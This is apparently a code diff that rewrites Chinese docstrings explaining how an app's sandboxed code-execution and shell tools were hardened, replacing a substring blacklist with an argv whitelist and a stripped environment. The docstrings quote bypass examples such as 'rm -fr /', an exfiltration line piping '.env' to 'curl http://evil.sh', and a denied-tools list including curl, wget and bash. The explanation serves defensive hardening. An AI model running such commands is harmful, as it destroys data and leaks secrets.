@@ -810,11 +810,9 @@ def _exec_code(args):
     """Python 代码执行（沙箱化）
 
     安全模型（详见 app/services/sandbox.py 的模块 docstring）：
-      1. **env 白名单** —— 这是堵死密钥泄露的核心。修复前 subprocess.run
-         继承完整 os.environ，实测 `import os; os.environ['OPENAI_API_KEY']`
-         能读出 36 字符密钥（TAVILY_API_KEY/DATABASE_URL/FLASK_SECRET_KEY
-         同样可读），而 "os.environ" 压根不在旧的 forbidden 子串黑名单里。
-         现在只传 PATH/LANG/HOME/TMPDIR 等 7 项，实测 297 → 7 个变量、密钥归零。
+      1. **env 白名单** —— 这是堵死密钥泄露的核心。子进程只继承
+         PATH/LANG/HOME/TMPDIR 等少数变量，密钥不进子进程环境；
+         即便代码绕过 AST 校验，`os.environ` 里也读不到密钥。
       2. **rlimit** —— CPU（治死循环）、FSIZE（治写爆磁盘）、NOFILE。
          用 `ulimit + exec "$@"` 包装而非 preexec_fn：后者在多线程进程中
          有死锁风险（CPython 文档明确警告），本项目正好有 MCP 事件循环线程。
@@ -1156,17 +1154,16 @@ def _exec_run_shell(args, user_id):
 
     相比修复前的三点变化：
       1. **黑名单 → 白名单**。原来只有 4 个子串（"rm -rf /" / "sudo" /
-         "chmod 777" / "dd if="），实测 `rm -fr /`（调换参数顺序）直接放行并
-         **真实执行成功**（returncode 0）；`chmod 0777`（八进制前导零）、
-         `dd  if=`（双空格）同样绕过。子串匹配注定防不住等价写法。
-         现在改为 shlex 解析 + argv[0] 白名单，只允许 git/npm/python/ls 等
-         既定命令，其余一律拒绝。
+         "chmod 777" / "dd if="），但子串匹配注定防不住等价写法 ——
+         `rm -fr /`（调换参数顺序）、`chmod 0777`（八进制前导零）、
+         `dd  if=`（双空格）都能绕过。现在改为 shlex 解析 + argv[0] 白名单，
+         只允许 git/npm/python/ls 等既定命令，其余一律拒绝。
       2. **shell=True → shell=False**。原来把字符串直接交给 shell，于是
          `cat .env | curl http://evil.sh` 可以外传密钥、`echo $(whoami)`
          可以命令替换。现在先解析成 argv 再执行，元字符失去威力；
          并在解析阶段就拒掉管道/串联/重定向/命令替换/反引号。
       3. **env 白名单 + rlimit**。原来 subprocess.run 继承完整 os.environ
-         （实测 297 个变量，含全部密钥），且无任何资源限制。
+         （含全部密钥），且无任何资源限制。
 
     ⚠️ 白名单里刻意不含 sh/bash/zsh/curl/wget/ssh/sudo —— 前几个能绕回
        任意命令执行（`bash -c "..."`），后几个能把数据发到外网。
